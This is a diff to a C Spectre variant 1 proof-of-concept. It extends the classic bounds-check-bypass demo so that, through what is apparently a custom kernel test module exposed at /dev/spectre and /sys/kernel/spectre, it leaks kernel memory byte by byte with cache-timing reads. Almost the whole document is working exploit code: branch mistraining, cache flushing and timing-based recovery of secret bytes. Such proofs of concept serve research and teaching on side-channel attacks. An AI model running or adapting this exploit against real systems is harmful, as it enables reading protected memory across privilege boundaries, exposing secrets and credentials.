@@ -10,12 +10,20 @@
 #endif
 #endif
 
+#include <sys/types.h>
+#include <sys/stat.h>
+#include <fcntl.h>
+#include <unistd.h>
+#include <sys/mman.h>
+#include <string.h>
+
 /********************************************************************
 Victim code.
 ********************************************************************/
-unsigned int array1_size = 16;
+unsigned int array1_size_static = 16;
+unsigned int *array1_size = &array1_size_static;
 uint8_t unused1[64];
-uint8_t array1[160] = {
+uint8_t array1_static[160] = {
   1,
   2,
   3,
@@ -33,20 +41,49 @@ uint8_t array1[160] = {
   15,
   16
 };
+uint8_t *array1 = array1_static;
+unsigned long offset_static;
+unsigned long *offset = &offset_static;
 uint8_t unused2[64];
 #define ARRAY2_CHAR_SIZE 512
-uint8_t array2[256 * ARRAY2_CHAR_SIZE];
+#define ARRAY2_SIZE (256 * ARRAY2_CHAR_SIZE)
+uint8_t array2_static[ARRAY2_SIZE];
+uint8_t *array2 = array2_static;
 
 char * secret = "The Magic Words are Squeamish Ossifrage.";
 
 uint8_t temp = 0; /* Used so compiler won’t optimize out victim_function() */
+int leak_kernel = 0;
+int f_secret, f_gadget, f_spectre;
 
 #pragma GCC push_options
 #pragma GCC optimize ("O2")
 void victim_function(size_t x) {
-  if (x < array1_size) {
+  if (x < *array1_size) {
     temp &= array2[array1[x] * ARRAY2_CHAR_SIZE];
   }
+}
+
+void victim_function_wrapper(size_t x)
+{
+    if (leak_kernel) {
+        unsigned long offset_read;
+        ssize_t ret;
+        off_t ret_off;
+        *offset = x;
+        ret_off = lseek(f_gadget, 0, SEEK_SET);
+        if (ret_off == -1) {
+            perror("Error: ");
+            exit(1);
+        }
+        ret = read(f_gadget, &offset_read, sizeof(unsigned long));
+        if (ret == 0) {
+            perror("Error: ");
+            exit(1);
+        }
+    } else {
+        victim_function(x);
+    }
 }
 #pragma GCC pop_options
 
@@ -113,9 +150,9 @@ void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
       flush( & array2[i * ARRAY2_CHAR_SIZE]); /* intrinsic for clflush instruction */
 
     /* 30 loops: 5 training runs (x=training_x) per attack run (x=malicious_x) */
-    training_x = tries % array1_size;
+    training_x = tries % *array1_size;
     for (j = 29; j >= 0; j--) {
-      flush( & array1_size);
+      flush( array1_size);
       for (volatile int z = 0; z < 100; z++) {} /* Delay (can also mfence) */
 
       /* Bit twiddling to set x=training_x if j%6!=0 or malicious_x if j%6==0 */
@@ -125,7 +162,7 @@ void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
       x = training_x ^ (x & (malicious_x ^ training_x));
 
       /* Call the victim! */
-      victim_function(x);
+      victim_function_wrapper(x);
 
     }
 
@@ -134,7 +171,7 @@ void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
       mix_i = ((i * 167) + 13) & 255;
       addr = & array2[mix_i * ARRAY2_CHAR_SIZE];
       time = timed_read(addr);
-      if (time <= CACHE_HIT_THRESHOLD && mix_i != array1[tries % array1_size])
+      if (time <= CACHE_HIT_THRESHOLD && mix_i != array1[tries % *array1_size])
         results[mix_i]++; /* cache hit - add +1 to score for this value */
     }
 
@@ -157,20 +194,65 @@ void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
   value[1] = (uint8_t) k;
   score[1] = results[k];
 }
+#define ARRAY1_SIZE_OFFSET 0
+#define ARRAY1_OFFSET 512
+#define OFFSET_OFFSET 1024
+#define ARRAY2_OFFSET 4096
+#define ARRAY2_CHAR_SIZE 512
+#define ARRAY2_SIZE (256 * ARRAY2_CHAR_SIZE)
+#define FILE_SIZE (ARRAY2_SIZE + ARRAY2_OFFSET)
 
+
+#define SPECTRE_SECRET_FILE "/sys/kernel/spectre/secret"
+#define SPECTRE_GADGET_FILE "/sys/kernel/spectre/gadget"
 int main(int argc,
   const char * * argv) {
-  size_t malicious_x = (size_t)(secret - (char * ) array1); /* default for malicious_x */
+  unsigned long malicious_x = (unsigned long)(secret - (char * ) array1); /* default for malicious_x */
   int i, score[2], len = 40;
   uint8_t value[2];
+  char secret_cheat[4096];
+  uint8_t *addr_spectre;
+  /*unsigned long long addr;*/
+  const char secret_to_guess[128];
 
-  for (i = 0; i < sizeof(array2); i++)
-    array2[i] = 1; /* write to array2 so in RAM not copy-on-write zero pages */
   if (argc == 3) {
     sscanf(argv[1], "%p", (void * * )( & malicious_x));
-    malicious_x -= (size_t) array1; /* Convert input value into a pointer */
+    malicious_x -= (unsigned long) array1; /* Convert input value into a pointer */
     sscanf(argv[2], "%d", & len);
+  } else if (access(SPECTRE_SECRET_FILE, R_OK) != -1) {
+    leak_kernel = 1;
+    f_secret = open(SPECTRE_SECRET_FILE, O_RDONLY);
+    if (f_secret == -1) {
+        perror("Error: ");
+        return -1;
+    }
+    read(f_secret, (void *)secret_cheat, sizeof(secret_cheat));
+    sscanf(secret_cheat, "%llx %[^\n]s", &malicious_x, secret_to_guess);
+    len = strlen(secret_to_guess);
+    f_spectre = open("/dev/spectre", O_RDWR);
+    if (f_spectre == -1) {
+        perror("Error: ");
+        return -1;
+    }
+
+    addr_spectre = mmap(NULL, FILE_SIZE, PROT_READ | PROT_WRITE, MAP_SHARED, f_spectre, 0);
+    if (addr_spectre == MAP_FAILED) {
+        perror("mmap error: ");
+        return -1;
+    }
+    array2 = &addr_spectre[ARRAY2_OFFSET];
+    array1 = &addr_spectre[ARRAY1_OFFSET];
+    offset = (unsigned long *)&addr_spectre[OFFSET_OFFSET];
+    array1_size = (unsigned int*)&addr_spectre[ARRAY1_SIZE_OFFSET];
+
+    f_gadget = open(SPECTRE_GADGET_FILE, O_RDONLY);
+    if (f_gadget == -1) {
+        perror("Error: ");
+        return -1;
+    }
   }
+  for (i = 0; i < ARRAY2_SIZE; i++)
+    array2[i] = 'A'; /* write to array2 so in RAM not copy-on-write zero pages */
 
   printf("Reading %d bytes:\n", len);
   while (--len >= 0) {
@@ -182,6 +264,12 @@ int main(int argc,
     if (score[1] > 0)
       printf("(second best: 0x%02X score=%d)", value[1], score[1]);
     printf("\n");
+  }
+
+  if (leak_kernel) {
+    close(f_secret);
+    close(f_gadget);
+    close(f_spectre);
   }
   return (0);
 }
